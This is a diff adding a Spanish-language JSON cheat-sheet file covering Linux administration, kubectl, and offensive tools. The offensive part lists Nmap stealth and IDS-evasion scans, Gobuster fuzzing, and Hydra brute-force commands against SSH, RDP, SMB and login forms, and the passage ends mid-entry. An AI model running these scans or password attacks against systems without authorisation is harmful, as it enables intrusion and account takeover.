+            "desc": "Crear usuario con shell",
+            "cmd": "useradd -m -s /bin/bash <usuario>"
+          },
+          {
+            "desc": "Cambiar contrasena",
+            "cmd": "passwd <usuario>"
+          },
+          {
+            "desc": "Eliminar usuario",
+            "cmd": "userdel -r <usuario>"
+          },
+          {
+            "desc": "Modificar usuario (agregar a grupo)",
+            "cmd": "usermod -aG sudo <usuario>"
+          },
+          {
+            "desc": "Ver usuarios del sistema",
+            "cmd": "cat /etc/passwd"
+          },
+          {
+            "desc": "Ver solo usuarios normales",
+            "cmd": "grep -v '/nologin\\|/false' /etc/passwd"
+          },
+          {
+            "desc": "Crear grupo",
+            "cmd": "groupadd <grupo>"
+          },
+          {
+            "desc": "Agregar usuario a grupo",
+            "cmd": "usermod -aG <grupo> <usuario>"
+          },
+          {
+            "desc": "Ver grupos de un usuario",
+            "cmd": "groups <usuario>"
+          },
+          {
+            "desc": "Ver historial de login",
+            "cmd": "last"
+          },
+          {
+            "desc": "Usuarios logueados",
+            "cmd": "who"
+          },
+          {
+            "desc": "Cambiar shell de usuario",
+            "cmd": "chsh -s /bin/zsh <usuario>"
+          },
+          {
+            "desc": "Bloquear usuario",
+            "cmd": "usermod -L <usuario>"
+          },
+          {
+            "desc": "Desbloquear usuario",
+            "cmd": "usermod -U <usuario>"
+          }
+        ]
+      },
+      {
+        "name": "Logs y Diagnostico",
+        "commands": [
+          {
+            "desc": "Ver log del sistema",
+            "cmd": "tail -f /var/log/syslog"
+          },
+          {
+            "desc": "Ver logs de autenticacion",
+            "cmd": "tail -f /var/log/auth.log"
+          },
+          {
+            "desc": "Journalctl: ultimos 100 logs",
+            "cmd": "journalctl -n 100"
+          },
+          {
+            "desc": "Journalctl en tiempo real",
+            "cmd": "journalctl -f"
+          },
+          {
+            "desc": "Journalctl por servicio",
+            "cmd": "journalctl -u nginx"
+          },
+          {
+            "desc": "Journalctl por rango de fechas",
+            "cmd": "journalctl --since \"2024-01-01\" --until \"2024-01-31\""
+          },
+          {
+            "desc": "Ver mensajes de error",
+            "cmd": "journalctl -p err"
+          },
+          {
+            "desc": "Kernel messages",
+            "cmd": "dmesg | tail -50"
+          },
+          {
+            "desc": "Informacion del sistema",
+            "cmd": "uname -a"
+          },
+          {
+            "desc": "Distribucion Linux",
+            "cmd": "cat /etc/os-release"
+          },
+          {
+            "desc": "CPU info",
+            "cmd": "lscpu"
+          },
+          {
+            "desc": "Memoria",
+            "cmd": "free -h"
+          },
+          {
+            "desc": "Discos",
+            "cmd": "lsblk"
+          }
+        ]
+      },
+      {
+        "name": "Busqueda de Texto (grep, awk, sed)",
+        "commands": [
+          {
+            "desc": "Buscar patron en archivos",
+            "cmd": "grep -rn \"padron\" /directorio/"
+          },
+          {
+            "desc": "Buscar con contexto (3 lineas)",
+            "cmd": "grep -B3 -A3 \"error\" /var/log/syslog"
+          },
+          {
+            "desc": "Buscar ignorando mayusculas",
+            "cmd": "grep -i \"pattern\" archivo"
+          },
+          {
+            "desc": "Buscar invertido (no coincidente)",
+            "cmd": "grep -v \"comentario\" archivo"
+          },
+          {
+            "desc": "Contar coincidencias",
+            "cmd": "grep -c \"error\" /var/log/syslog"
+          },
+          {
+            "desc": "Extraer campo con awk",
+            "cmd": "awk '{print $1, $4}' archivo.log"
+          },
+          {
+            "desc": "Filtrar con awk por condicion",
+            "cmd": "awk '$3 > 100' datos.txt"
+          },
+          {
+            "desc": "Reemplazar texto con sed",
+            "cmd": "sed -i 's/viejo/nuevo/g' archivo"
+          },
+          {
+            "desc": "Eliminar lineas vacias con sed",
+            "cmd": "sed '/^$/d' archivo"
+          },
+          {
+            "desc": "Extraer IPs con grep+awk",
+            "cmd": "cat access.log | awk '{print $1}' | sort -u"
+          },
+          {
+            "desc": "Contar lineas",
+            "cmd": "wc -l archivo"
+          },
+          {
+            "desc": "Ordenar y contar unicos",
+            "cmd": "sort archivo | uniq -c | sort -rn"
+          }
+        ]
+      },
+      {
+        "name": "Crontab y Automatizacion",
+        "commands": [
+          {
+            "desc": "Editar crontab del usuario",
+            "cmd": "crontab -e"
+          },
+          {
+            "desc": "Listar tareas",
+            "cmd": "crontab -l"
+          },
+          {
+            "desc": "Eliminar todas las tareas",
+            "cmd": "crontab -r"
+          },
+          {
+            "desc": "Ejecutar cada minuto",
+            "cmd": "* * * * * /script.sh"
+          },
+          {
+            "desc": "Ejecutar cada hora",
+            "cmd": "0 * * * * /script.sh"
+          },
+          {
+            "desc": "Ejecutar diariamente a las 3am",
+            "cmd": "0 3 * * * /script.sh"
+          },
+          {
+            "desc": "Ejecutar cada lunes",
+            "cmd": "0 0 * * 1 /script.sh"
+          },
+          {
+            "desc": "Ejecutar cada 5 minutos",
+            "cmd": "*/5 * * * * /script.sh"
+          }
+        ]
+      },
+      {
+        "name": "Compresion y Archivos",
+        "commands": [
+          {
+            "desc": "Crear archivo tar.gz",
+            "cmd": "tar -czvf archivo.tar.gz /directorio/"
+          },
+          {
+            "desc": "Extraer tar.gz",
+            "cmd": "tar -xzvf archivo.tar.gz"
+          },
+          {
+            "desc": "Extraer a directorio especifico",
+            "cmd": "tar -xzvf archivo.tar.gz -C /destino/"
+          },
+          {
+            "desc": "Crear archivo zip",
+            "cmd": "zip -r archivo.zip /directorio/"
+          },
+          {
+            "desc": "Extraer zip",
+            "cmd": "unzip archivo.zip"
+          },
+          {
+            "desc": "Extraer a directorio especifico",
+            "cmd": "unzip archivo.zip -d /destino/"
+          },
+          {
+            "desc": "Ver contenido de zip sin extraer",
+            "cmd": "unzip -l archivo.zip"
+          },
+          {
+            "desc": "Comprimir con gzip",
+            "cmd": "gzip archivo"
+          },
+          {
+            "desc": "Descomprimir gzip",
+            "cmd": "gunzip archivo.gz"
+          }
+        ]
+      }
+    ]
+  },
+  "kubernetes": {
+    "title": "Kubernetes Cheat Sheet",
+    "description": "Orquestacion de contenedores: kubectl, pods, deployments, services, configmaps, secrets, redes y debugging.",
+    "icon": "<svg viewBox=\"0 0 24 24\" fill=\"none\" stroke=\"currentColor\" stroke-width=\"2\"><path d=\"M12 2L2 7l10 5 10-5-10-5zM2 17l10 5 10-5M2 12l10 5 10-5\"/></svg>",
+    "sections": [
+      {
+        "name": "Informacion del Cluster",
+        "commands": [
+          {
+            "desc": "Ver info del cluster",
+            "cmd": "kubectl cluster-info"
+          },
+          {
+            "desc": "Ver nodos",
+            "cmd": "kubectl get nodes"
+          },
+          {
+            "desc": "Ver nodos con detalles",
+            "cmd": "kubectl get nodes -o wide"
+          },
+          {
+            "desc": "Describir nodo",
+            "cmd": "kubectl describe node <nombre>"
+          },
+          {
+            "desc": "Ver namespaces",
+            "cmd": "kubectl get namespaces"
+          },
+          {
+            "desc": "Crear namespace",
+            "cmd": "kubectl create namespace <nombre>"
+          },
+          {
+            "desc": "Cambiar namespace por defecto",
+            "cmd": "kubectl config set-context --current --namespace=<nombre>"
+          },
+          {
+            "desc": "Ver eventos del cluster",
+            "cmd": "kubectl get events --sort-by=.metadata.creationTimestamp"
+          },
+          {
+            "desc": "Ver API resources",
+            "cmd": "kubectl api-resources"
+          },
+          {
+            "desc": "Version de kubectl y servidor",
+            "cmd": "kubectl version"
+          }
+        ]
+      },
+      {
+        "name": "Pods",
+        "commands": [
+          {
+            "desc": "Listar pods",
+            "cmd": "kubectl get pods"
+          },
+          {
+            "desc": "Listar pods con IP y nodos",
+            "cmd": "kubectl get pods -o wide"
+          },
+          {
+            "desc": "Listar pods (todos los namespaces)",
+            "cmd": "kubectl get pods -A"
+          },
+          {
+            "desc": "Describir pod",
+            "cmd": "kubectl describe pod <nombre>"
+          },
+          {
+            "desc": "Crear pod desde YAML",
+            "cmd": "kubectl apply -f pod.yaml"
+          },
+          {
+            "desc": "Eliminar pod",
+            "cmd": "kubectl delete pod <nombre>"
+          },
+          {
+            "desc": "Eliminar pod forzosamente",
+            "cmd": "kubectl delete pod <nombre> --grace-period=0 --force"
+          },
+          {
+            "desc": "Ejecutar comando en pod",
+            "cmd": "kubectl exec -it <pod> -- /bin/bash"
+          },
+          {
+            "desc": "Logs de pod",
+            "cmd": "kubectl logs <pod>"
+          },
+          {
+            "desc": "Logs en tiempo real",
+            "cmd": "kubectl logs -f <pod>"
+          },
+          {
+            "desc": "Logs de contenedor especifico",
+            "cmd": "kubectl logs <pod> -c <contenedor>"
+          },
+          {
+            "desc": "Logs previos (crashed)",
+            "cmd": "kubectl logs <pod> --previous"
+          },
+          {
+            "desc": "Copiar archivo del pod",
+            "cmd": "kubectl cp <pod>:/ruta/archivo ./local"
+          },
+          {
+            "desc": "Port forward a pod",
+            "cmd": "kubectl port-forward <pod> 8080:80"
+          },
+          {
+            "desc": "Pod temporal (one-off)",
+            "cmd": "kubectl run tmp --rm -it --image=alpine -- /bin/sh"
+          }
+        ]
+      },
+      {
+        "name": "Deployments y ReplicaSets",
+        "commands": [
+          {
+            "desc": "Listar deployments",
+            "cmd": "kubectl get deployments"
+          },
+          {
+            "desc": "Describir deployment",
+            "cmd": "kubectl describe deployment <nombre>"
+          },
+          {
+            "desc": "Crear deployment",
+            "cmd": "kubectl create deployment <nombre> --image=<imagen>"
+          },
+          {
+            "desc": "Crear con replicas",
+            "cmd": "kubectl create deployment <nombre> --image=<imagen> --replicas=3"
+          },
+          {
+            "desc": "Aplicar desde YAML",
+            "cmd": "kubectl apply -f deployment.yaml"
+          },
+          {
+            "desc": "Eliminar deployment",
+            "cmd": "kubectl delete deployment <nombre>"
+          },
+          {
+            "desc": "Escalar deployment",
+            "cmd": "kubectl scale deployment <nombre> --replicas=5"
+          },
+          {
+            "desc": "Rollout: ver historial",
+            "cmd": "kubectl rollout history deployment/<nombre>"
+          },
+          {
+            "desc": "Rollout: ver estado",
+            "cmd": "kubectl rollout status deployment/<nombre>"
+          },
+          {
+            "desc": "Rollout: revertir",
+            "cmd": "kubectl rollout undo deployment/<nombre>"
+          },
+          {
+            "desc": "Rollout: revertir a revision",
+            "cmd": "kubectl rollout undo deployment/<nombre> --to-revision=2"
+          },
+          {
+            "desc": "Actualizar imagen",
+            "cmd": "kubectl set image deployment/<nombre> <contenedor>=<nueva-imagen>"
+          },
+          {
+            "desc": "Auto-escalar HPA",
+            "cmd": "kubectl autoscale deployment <nombre> --min=2 --max=10 --cpu-percent=70"
+          }
+        ]
+      },
+      {
+        "name": "Services",
+        "commands": [
+          {
+            "desc": "Listar services",
+            "cmd": "kubectl get services"
+          },
+          {
+            "desc": "Describir service",
+            "cmd": "kubectl describe service <nombre>"
+          },
+          {
+            "desc": "Crear service NodePort",
+            "cmd": "kubectl expose deployment <nombre> --port=80 --type=NodePort"
+          },
+          {
+            "desc": "Crear service ClusterIP",
+            "cmd": "kubectl expose deployment <nombre> --port=80 --type=ClusterIP"
+          },
+          {
+            "desc": "Crear service LoadBalancer",
+            "cmd": "kubectl expose deployment <nombre> --port=80 --type=LoadBalancer"
+          },
+          {
+            "desc": "Eliminar service",
+            "cmd": "kubectl delete service <nombre>"
+          },
+          {
+            "desc": "Ver endpoints",
+            "cmd": "kubectl get endpoints <service>"
+          },
+          {
+            "desc": "Acceder a service localmente",
+            "cmd": "kubectl port-forward service/<nombre> 8080:80"
+          }
+        ]
+      },
+      {
+        "name": "ConfigMaps y Secrets",
+        "commands": [
+          {
+            "desc": "Crear ConfigMap desde literal",
+            "cmd": "kubectl create configmap <nombre> --from-literal=key=value"
+          },
+          {
+            "desc": "Crear ConfigMap desde archivo",
+            "cmd": "kubectl create configmap <nombre> --from-file=archivo.conf"
+          },
+          {
+            "desc": "Listar ConfigMaps",
+            "cmd": "kubectl get configmaps"
+          },
+          {
+            "desc": "Ver contenido de ConfigMap",
+            "cmd": "kubectl get configmap <nombre> -o yaml"
+          },
+          {
+            "desc": "Eliminar ConfigMap",
+            "cmd": "kubectl delete configmap <nombre>"
+          },
+          {
+            "desc": "Crear Secret desde literal",
+            "cmd": "kubectl create secret generic <nombre> --from-literal=password=valor"
+          },
+          {
+            "desc": "Crear Secret desde archivo",
+            "cmd": "kubectl create secret generic <nombre> --from-file=./credentials"
+          },
+          {
+            "desc": "Crear TLS Secret",
+            "cmd": "kubectl create secret tls <nombre> --cert=cert.pem --key=key.pem"
+          },
+          {
+            "desc": "Listar Secrets",
+            "cmd": "kubectl get secrets"
+          },
+          {
+            "desc": "Ver Secret (base64 decode)",
+            "cmd": "kubectl get secret <nombre> -o jsonpath='{.data.password}' | base64 -d"
+          },
+          {
+            "desc": "Eliminar Secret",
+            "cmd": "kubectl delete secret <nombre>"
+          }
+        ]
+      },
+      {
+        "name": "Ingress y Networking",
+        "commands": [
+          {
+            "desc": "Listar Ingress",
+            "cmd": "kubectl get ingress"
+          },
+          {
+            "desc": "Describir Ingress",
+            "cmd": "kubectl describe ingress <nombre>"
+          },
+          {
+            "desc": "Eliminar Ingress",
+            "cmd": "kubectl delete ingress <nombre>"
+          },
+          {
+            "desc": "Listar NetworkPolicies",
+            "cmd": "kubectl get networkpolicies"
+          },
+          {
+            "desc": "Ver IPs de pods de un servicio",
+            "cmd": "kubectl get endpoints <service> -o jsonpath='{.subsets[*].addresses[*].ip}'"
+          }
+        ]
+      },
+      {
+        "name": "Storage y PersistentVolumes",
+        "commands": [
+          {
+            "desc": "Listar PersistentVolumes",
+            "cmd": "kubectl get pv"
+          },
+          {
+            "desc": "Listar PersistentVolumeClaims",
+            "cmd": "kubectl get pvc"
+          },
+          {
+            "desc": "Describir PV",
+            "cmd": "kubectl describe pv <nombre>"
+          },
+          {
+            "desc": "Eliminar PVC",
+            "cmd": "kubectl delete pvc <nombre>"
+          },
+          {
+            "desc": "Listar StorageClasses",
+            "cmd": "kubectl get storageclass"
+          }
+        ]
+      },
+      {
+        "name": "Debugging y Utilidades",
+        "commands": [
+          {
+            "desc": "Pod temporal para debug",
+            "cmd": "kubectl run debug --rm -it --image=nicolaka/netshoot -- /bin/bash"
+          },
+          {
+            "desc": "Aplicar YAML",
+            "cmd": "kubectl apply -f <archivo.yaml>"
+          },
+          {
+            "desc": "Eliminar desde YAML",
+            "cmd": "kubectl delete -f <archivo.yaml>"
+          },
+          {
+            "desc": "Ver YAML de un recurso",
+            "cmd": "kubectl get <recurso> <nombre> -o yaml"
+          },
+          {
+            "desc": "Ver JSON de un recurso",
+            "cmd": "kubectl get <recurso> <nombre> -o json"
+          },
+          {
+            "desc": "Filtrar con jsonpath",
+            "cmd": "kubectl get pods -o jsonpath='{.items[*].metadata.name}'"
+          },
+          {
+            "desc": "Filtrar con label selector",
+            "cmd": "kubectl get pods -l app=nginx"
+          },
+          {
+            "desc": "Annotar recurso",
+            "cmd": "kubectl annotate <recurso> <nombre> key=value"
+          },
+          {
+            "desc": "Label recurso",
+            "cmd": "kubectl label <recurso> <nombre> env=prod"
+          },
+          {
+            "desc": "Ver uso de recursos por pod",
+            "cmd": "kubectl top pods"
+          },
+          {
+            "desc": "Ver uso de recursos por nodo",
+            "cmd": "kubectl top nodes"
+          }
+        ]
+      }
+    ]
+  },
+  "nmap": {
+    "title": "Nmap Cheat Sheet",
+    "description": "Escaner de redes y puertos: reconocimiento activo, deteccion de servicios, OS fingerprinting, scripts NSE y evasion.",
+    "icon": "<svg viewBox=\"0 0 24 24\" fill=\"none\" stroke=\"currentColor\" stroke-width=\"2\"><path d=\"M2 12h20M12 2v20\"/></svg>",
+    "sections": [
+      {
+        "name": "Escaneo Basico",
+        "commands": [
+          {
+            "desc": "Ping scan (descubrir hosts)",
+            "cmd": "nmap -sn 192.168.1.0/24"
+          },
+          {
+            "desc": "Escaneo de puertos comunes",
+            "cmd": "nmap 192.168.1.1"
+          },
+          {
+            "desc": "Escaneo rapido (top 1000)",
+            "cmd": "nmap -F <ip>"
+          },
+          {
+            "desc": "Escaneo rapido intensivo",
+            "cmd": "nmap --top-ports 100 -T4 <ip>"
+          },
+          {
+            "desc": "Todos los puertos (1-65535)",
+            "cmd": "nmap -p- <ip>"
+          },
+          {
+            "desc": "Rango de puertos especifico",
+            "cmd": "nmap -p 80,443,8080 <ip>"
+          },
+          {
+            "desc": "Rango de puertos",
+            "cmd": "nmap -p 1-1024 <ip>"
+          },
+          {
+            "desc": "Escaneo con timing agresivo",
+            "cmd": "nmap -T4 <ip>"
+          },
+          {
+            "desc": "Escaneo silencioso (SYN)",
+            "cmd": "nmap -sS <ip>"
+          },
+          {
+            "desc": "Escaneo TCP completo",
+            "cmd": "nmap -sT <ip>"
+          },
+          {
+            "desc": "Escaneo UDP",
+            "cmd": "nmap -sU <ip>"
+          },
+          {
+            "desc": "Ping scan sin puertos",
+            "cmd": "nmap -sn -PE <ip>"
+          }
+        ]
+      },
+      {
+        "name": "Deteccion de Servicios y OS",
+        "commands": [
+          {
+            "desc": "Deteccion de versiones",
+            "cmd": "nmap -sV <ip>"
+          },
+          {
+            "desc": "Deteccion de OS",
+            "cmd": "nmap -O <ip>"
+          },
+          {
+            "desc": "Escaneo agresivo (OS+Versiones+Scripts)",
+            "cmd": "nmap -A -T4 <ip>"
+          },
+          {
+            "desc": "Deteccion de versiones intensiva",
+            "cmd": "nmap -sV --version-intensity 9 <ip>"
+          },
+          {
+            "desc": "Solo puertos abiertos",
+            "cmd": "nmap -Pn <ip>"
+          },
+          {
+            "desc": "Escaneo con ACK para mapear firewall",
+            "cmd": "nmap -sA <ip>"
+          },
+          {
+            "desc": "Escaneo Window",
+            "cmd": "nmap -sW <ip>"
+          },
+          {
+            "desc": "Escaneo NULL (sin flags)",
+            "cmd": "nmap -sN <ip>"
+          },
+          {
+            "desc": "Escaneo FIN",
+            "cmd": "nmap -sF <ip>"
+          },
+          {
+            "desc": "Escaneo Xmas (FIN+PSH+URG)",
+            "cmd": "nmap -sX <ip>"
+          }
+        ]
+      },
+      {
+        "name": "Scripts NSE",
+        "commands": [
+          {
+            "desc": "Script de vulnerabilidades",
+            "cmd": "nmap --script vuln <ip>"
+          },
+          {
+            "desc": "Script de descubrimiento",
+            "cmd": "nmap --script discovery <ip>"
+          },
+          {
+            "desc": "Script safe",
+            "cmd": "nmap --script safe <ip>"
+          },
+          {
+            "desc": "Scripts de brute force",
+            "cmd": "nmap --script brute <ip>"
+          },
+          {
+            "desc": "SMB discovery",
+            "cmd": "nmap --script smb-enum-shares,smb-enum-users <ip>"
+          },
+          {
+            "desc": "HTTP titles",
+            "cmd": "nmap --script http-title <ip>"
+          },
+          {
+            "desc": "DNS enumeration",
+            "cmd": "nmap --script dns-brute <ip>"
+          },
+          {
+            "desc": "SSH algorithms",
+            "cmd": "nmap --script ssh2-enum-algos <ip>"
+          },
+          {
+            "desc": "SSL certificates",
+            "cmd": "nmap --script ssl-cert <ip>"
+          },
+          {
+            "desc": "MySQL info",
+            "cmd": "nmap --script mysql-info <ip>"
+          },
+          {
+            "desc": "Listar scripts disponibles",
+            "cmd": "ls /usr/share/nmap/scripts/"
+          },
+          {
+            "desc": "Actualizar scripts NSE",
+            "cmd": "nmap --script-updatedb"
+          }
+        ]
+      },
+      {
+        "name": "Evasion y Stealth",
+        "commands": [
+          {
+            "desc": "Evasion con decoys (D)",
+            "cmd": "nmap -D RND:10 <ip>"
+          },
+          {
+            "desc": "Evasion con source port",
+            "cmd": "nmap --source-port 53 <ip>"
+          },
+          {
+            "desc": "Evasion con fragmentacion",
+            "cmd": "nmap -f <ip>"
+          },
+          {
+            "desc": "Cambiar MTU para evadir",
+            "cmd": "nmap --mtu 24 <ip>"
+          },
+          {
+            "desc": "Decoy especifico",
+            "cmd": "nmap -D 192.168.1.5,10.0.0.5,ME <ip>"
+          },
+          {
+            "desc": "Slow scan para evadir IDS",
+            "cmd": "nmap -T0 -Pn <ip>"
+          },
+          {
+            "desc": "Evasion con data length",
+            "cmd": "nmap --data-length 25 <ip>"
+          },
+          {
+            "desc": "Random host ordering",
+            "cmd": "nmap --randomize-hosts 192.168.1.0/24"
+          },
+          {
+            "desc": "Spoof MAC address",
+            "cmd": "nmap --spoof-mac 0 <ip>"
+          }
+        ]
+      },
+      {
+        "name": "Salida y Reportes",
+        "commands": [
+          {
+            "desc": "Guardar formato normal",
+            "cmd": "nmap -oN resultado.txt <ip>"
+          },
+          {
+            "desc": "Guardar en XML",
+            "cmd": "nmap -oX resultado.xml <ip>"
+          },
+          {
+            "desc": "Guardar formato grepable",
+            "cmd": "nmap -oG resultado.txt <ip>"
+          },
+          {
+            "desc": "Guardar todos los formatos",
+            "cmd": "nmap -oA resultado <ip>"
+          },
+          {
+            "desc": "Verbose",
+            "cmd": "nmap -v <ip>"
+          },
+          {
+            "desc": "Verbose maximo",
+            "cmd": "nmap -vv <ip>"
+          },
+          {
+            "desc": "Excluir hosts del escaneo",
+            "cmd": "nmap --exclude 192.168.1.1 <red>"
+          },
+          {
+            "desc": "Excluir desde archivo",
+            "cmd": "nmap --excludefile exclude.txt <red>"
+          },
+          {
+            "desc": "Resume escaneo interrumpido",
+            "cmd": "nmap --resume resultado.xml"
+          }
+        ]
+      },
+      {
+        "name": "Escaneos Combinados",
+        "commands": [
+          {
+            "desc": "Escaneo completo de red",
+            "cmd": "nmap -sV -O -A -p- 192.168.1.0/24"
+          },
+          {
+            "desc": "Buscar hosts web",
+            "cmd": "nmap -p 80,443,8080,8443 --open 192.168.1.0/24"
+          },
+          {
+            "desc": "Encontrar servidores SSH",
+            "cmd": "nmap -p 22 --open 192.168.1.0/24"
+          },
+          {
+            "desc": "Encontrar BDs expuestas",
+            "cmd": "nmap -p 3306,5432,1433,27017 --open 192.168.1.0/24"
+          },
+          {
+            "desc": "Listar servicios de un host",
+            "cmd": "nmap -sV --open <ip>"
+          }
+        ]
+      }
+    ]
+  },
+  "gobuster": {
+    "title": "Gobuster Cheat Sheet",
+    "description": "Fuzzing de directorios, subdominios, virtual hosts y buckets S3 con soporte multihilo.",
+    "icon": "<svg viewBox=\"0 0 24 24\" fill=\"none\" stroke=\"currentColor\" stroke-width=\"2\"><polygon points=\"12 2 2 7 12 12 22 7 12 2\"/><polyline points=\"2 17 12 22 22 17\"/><polyline points=\"2 12 12 17 22 12\"/></svg>",
+    "sections": [
+      {
+        "name": "Directorios y Archivos (dir)",
+        "commands": [
+          {
+            "desc": "Escaneo basico de directorios",
+            "cmd": "gobuster dir -u http://target.com -w /usr/share/wordlists/dirb/common.txt"
+          },
+          {
+            "desc": "Con extension especifica",
+            "cmd": "gobuster dir -u http://target.com -w wordlist.txt -x php,html,txt"
+          },
+          {
+            "desc": "Multiples extensiones",
+            "cmd": "gobuster dir -u http://target.com -w wordlist.txt -x php,html,js,txt,bak"
+          },
+          {
+            "desc": "Numero de hilos",
+            "cmd": "gobuster dir -u http://target.com -w wordlist.txt -t 50"
+          },
+          {
+            "desc": "Excluir codigo de estado",
+            "cmd": "gobuster dir -u http://target.com -w wordlist.txt -b 404,403"
+          },
+          {
+            "desc": "Incluir solo codigo especifico",
+            "cmd": "gobuster dir -u http://target.com -w wordlist.txt -s 200,301,302"
+          },
+          {
+            "desc": "Con cookies de sesion",
+            "cmd": "gobuster dir -u http://target.com -w wordlist.txt -c 'session=abc123'"
+          },
+          {
+            "desc": "Con User-Agent custom",
+            "cmd": "gobuster dir -u http://target.com -w wordlist.txt -a 'Mozilla/5.0'"
+          },
+          {
+            "desc": "Con header personalizado",
+            "cmd": "gobuster dir -u http://target.com -w wordlist.txt -H 'Authorization: Bearer token'"
+          },
+          {
+            "desc": "Seguir redirects",
+            "cmd": "gobuster dir -u http://target.com -w wordlist.txt -r"
+          },
+          {
+            "desc": "Modo verbose",
+            "cmd": "gobuster dir -u http://target.com -w wordlist.txt -v"
+          },
+          {
+            "desc": "Output a archivo",
+            "cmd": "gobuster dir -u http://target.com -w wordlist.txt -o resultados.txt"
+          },
+          {
+            "desc": "Con proxy",
+            "cmd": "gobuster dir -u http://target.com -w wordlist.txt --proxy http://127.0.0.1:8080"
+          },
+          {
+            "desc": "Sin verificacion TLS",
+            "cmd": "gobuster dir -u https://target.com -w wordlist.txt -k"
+          },
+          {
+            "desc": "Delay entre requests",
+            "cmd": "gobuster dir -u http://target.com -w wordlist.txt --delay 200ms"
+          }
+        ]
+      },
+      {
+        "name": "Subdominios (dns)",
+        "commands": [
+          {
+            "desc": "Fuzzing de subdominios",
+            "cmd": "gobuster dns -d target.com -w wordlist.txt"
+          },
+          {
+            "desc": "Mostrar IPs",
+            "cmd": "gobuster dns -d target.com -w wordlist.txt --show-ips"
+          },
+          {
+            "desc": "Wildcard",
+            "cmd": "gobuster dns -d target.com -w wordlist.txt --wildcard"
+          },
+          {
+            "desc": "Con multiples hilos",
+            "cmd": "gobuster dns -d target.com -w wordlist.txt -t 50"
+          },
+          {
+            "desc": "Excluir IP especifica",
+            "cmd": "gobuster dns -d target.com -w wordlist.txt --exclude-ip 1.2.3.4"
+          },
+          {
+            "desc": "Output a archivo",
+            "cmd": "gobuster dns -d target.com -w wordlist.txt -o subdominios.txt"
+          },
+          {
+            "desc": "Con resolvers custom",
+            "cmd": "gobuster dns -d target.com -w wordlist.txt --resolver 8.8.8.8"
+          }
+        ]
+      },
+      {
+        "name": "Virtual Hosts (vhost)",
+        "commands": [
+          {
+            "desc": "Fuzzing de virtual hosts",
+            "cmd": "gobuster vhost -u http://target.com -w wordlist.txt"
+          },
+          {
+            "desc": "Incluir dominios wildcard",
+            "cmd": "gobuster vhost -u http://target.com -w wordlist.txt --append-domain"
+          },
+          {
+            "desc": "Multiples hilos",
+            "cmd": "gobuster vhost -u http://target.com -w wordlist.txt -t 30"
+          }
+        ]
+      },
+      {
+        "name": "Fuzzing (fuzz)",
+        "commands": [
+          {
+            "desc": "Fuzzing de URL con FUZZ",
+            "cmd": "gobuster fuzz -u http://target.com/FUZZ -w wordlist.txt"
+          },
+          {
+            "desc": "Fuzzing de parametros",
+            "cmd": "gobuster fuzz -u 'http://target.com/page?id=FUZZ' -w wordlist.txt"
+          },
+          {
+            "desc": "Excluir por tamano de respuesta",
+            "cmd": "gobuster fuzz -u http://target.com/FUZZ -w wordlist.txt --exclude-length 0,1234"
+          }
+        ]
+      },
+      {
+        "name": "Wordlists Recomendadas",
+        "commands": [
+          {
+            "desc": "SecLists Common",
+            "cmd": "/usr/share/wordlists/seclists/Discovery/Web-Content/common.txt"
+          },
+          {
+            "desc": "SecLists Big",
+            "cmd": "/usr/share/wordlists/seclists/Discovery/Web-Content/big.txt"
+          },
+          {
+            "desc": "Dirb Common",
+            "cmd": "/usr/share/wordlists/dirb/common.txt"
+          },
+          {
+            "desc": "raft-medium-directories",
+            "cmd": "/usr/share/wordlists/seclists/Discovery/Web-Content/raft-medium-directories.txt"
+          }
+        ]
+      }
+    ]
+  },
+  "hydra": {
+    "title": "Hydra Cheat Sheet",
+    "description": "Ataques de fuerza bruta y diccionario contra servicios de red: SSH, FTP, HTTP, SMB, RDP y mas.",
+    "icon": "<svg viewBox=\"0 0 24 24\" fill=\"none\" stroke=\"currentColor\" stroke-width=\"2\"><path d=\"M2 12l5-5m0 10l-5-5\"/><path d=\"M7 12h14\"/></svg>",
+    "sections": [
+      {
+        "name": "Fuerza Bruta Basica",
+        "commands": [
+          {
+            "desc": "SSH con usuario y wordlist",
+            "cmd": "hydra -l user -P /usr/share/wordlists/rockyou.txt <ip> ssh"
+          },
+          {
+            "desc": "SSH con lista de usuarios y contrasenas",
+            "cmd": "hydra -L users.txt -P pass.txt <ip> ssh"
+          },
+          {
+            "desc": "FTP con usuario y wordlist",
+            "cmd": "hydra -l user -P pass.txt <ip> ftp"
+          },
+          {
+            "desc": "FTP anonimo",
+            "cmd": "hydra -l anonymous -p \"\" <ip> ftp"
+          },
+          {
+            "desc": "HTTP Basic Auth",
+            "cmd": "hydra -l admin -P pass.txt <ip> http-get /admin/"
+          },
+          {
+            "desc": "HTTP POST Form (login)",
+            "cmd": "hydra -l admin -P pass.txt <ip> http-post-form \"/login:user=^USER^&pass=^PASS^:F=incorrect\""
+          },
+          {
+            "desc": "RDP",
+            "cmd": "hydra -l administrator -P pass.txt <ip> rdp"
+          },
+          {
+            "desc": "SMB",
+            "cmd": "hydra -l admin -P pass.txt <ip> smb"
+          },
+          {
+            "desc": "Telnet",
+            "cmd": "hydra -l admin -P pass.txt <ip> telnet"
+          },
+          {
+            "desc": "MySQL",
+            "cmd": "hydra -l root -P pass.txt <ip> mysql"
+          },
+          {
+            "desc": "PostgreSQL",
+            "cmd": "hydra -l postgres -P pass.txt <ip> postgres"
+          },
+          {
+            "desc": "VNC (solo pass)",
+            "cmd": "hydra -P pass.txt <ip> vnc"
+          }
+        ]
+      },
+      {
+        "name": "HTTP Form Detallado",
+        "commands": [
+          {
+            "desc": "Login fallido por string",
+            "cmd": "hydra -l admin -P pass.txt <ip> http-post-form \"/login:user=^USER^&pass=^PASS^:F=Invalid credentials\""
+          },
+          {
+            "desc": "Login exitoso por redirect",
+            "cmd": "hydra -l admin -P pass.txt <ip> http-post-form \"/login:user=^USER^&pass=^PASS^:S=/dashboard\""
+          },
+          {
+            "desc": "Cookie en request",
+            "cmd": "hydra -l admin -P pass.txt <ip> http-post-form \"/login:user=^USER^&pass=^PASS^:F=error:C=PHPSESSID=abc123\""
+          },
+          {
+            "desc": "Con verbose",
+            "cmd": "hydra -l admin -P pass.txt -V <ip> http-post-form \"/login:user=^USER^&pass=^PASS^:F=error\""
+          }
+        ]
+      },
+      {
+        "name": "Opciones de Ataque",
+        "commands": [
+          {
+            "desc": "Numero de hilos (paralelismo)",
+            "cmd": "hydra -l user -P pass.txt -t 16 <ip> ssh"
+          },
+          {
+            "desc": "Timeout de conexion",
+            "cmd": "hydra -l user -P pass.txt -w 5 <ip> ssh"
+          },
+          {
+            "desc": "Probar pass = user",
+            "cmd": "hydra -l user -P pass.txt -e s <ip> ssh"
+          },
+          {
+            "desc": "Probar pass vacio",
